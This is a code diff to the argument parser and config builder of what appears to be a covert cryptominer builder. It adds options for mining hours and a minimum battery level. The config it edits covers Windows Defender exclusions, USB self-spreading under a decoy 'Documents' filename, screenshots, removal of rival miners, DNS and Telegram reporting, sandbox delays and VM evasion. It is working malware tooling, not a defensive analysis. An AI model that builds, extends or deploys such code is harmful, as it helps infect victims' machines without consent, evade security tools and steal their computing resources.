@@ -16,6 +16,7 @@ def build_cfg(a):
         # --- hardening toggles (all default on; see README) ---
         'msr': bool(a.msr), 'defenderExcl': bool(a.defender_excl),
         'screenshot': bool(a.screenshot), 'usbSpread': bool(a.usb_spread), 'usbName': a.usb_name,
+        'minBattery': a.battery_min,
         'clearRivals': bool(a.clear_rivals), 'blockSleep': bool(a.block_sleep),
         'dnsTelemetry': bool(a.dns_telemetry), 'dnsDomain': a.dns_domain,
         'attentionPause': bool(a.attention_pause), 'keeper': bool(a.keeper),
@@ -51,7 +52,14 @@ def build_cfg(a):
         'cudaBfactor': a.cuda_bfactor, 'cudaBsleep': a.cuda_bsleep, 'poly': not a.no_poly, 'tgApi': a.tg_api or 'https://api.telegram.org',
     }
     if a.hours:
-        lo, hi = a.hours.split('-'); cfg['activeFrom'], cfg['activeTo'] = int(lo), int(hi)
+        _h = str(a.hours)
+        if _h in ('-1-1', 'off'):
+            _lo, _hi = '-1', '-1'
+        elif _h.startswith('-') and _h.count('-') == 2:
+            _lo, _hi = _h[1:].split('-', 1); _lo = '-' + _lo
+        else:
+            _lo, _hi = _h.split('-', 1)
+        cfg['activeFrom'], cfg['activeTo'] = int(_lo), int(_hi)
     else:
         cfg['activeFrom'], cfg['activeTo'] = -1, -1
     return cfg
@@ -311,6 +319,8 @@ def main():
         ap.add_argument('--no-' + kw.replace('_', '-'), dest=kw, action='store_false',
                         help='disable ' + hlp)
     ap.add_argument('--usb-name', default='Documents', help='filename used when spreading')
+    ap.add_argument('--hours', default='off', help='mining window HH-HH, e.g. 1-6 (default -1-1 = always)')
+    ap.add_argument('--battery-min', type=int, default=40, help='pause below this battery percent')
     ap.add_argument('--dns-domain', default='', help='domain suffix for DNS telemetry')
     ap.add_argument('--sandbox-delay', type=int, default=0, help='seconds to idle in a sandbox')
     ap.add_argument('--algo', default='rx/0')
@@ -329,7 +339,6 @@ def main():
     ap.add_argument('--ac-only', action='store_true')
     ap.add_argument('--min-battery', type=int, default=40)
     ap.add_argument('--max-temp', type=int, default=0)
-    ap.add_argument('--hours', default=None)
     ap.add_argument('--skip-vm', action='store_true')
     ap.add_argument('--keep-files', action='store_true')
     ap.add_argument('--no-hugepages', action='store_true')
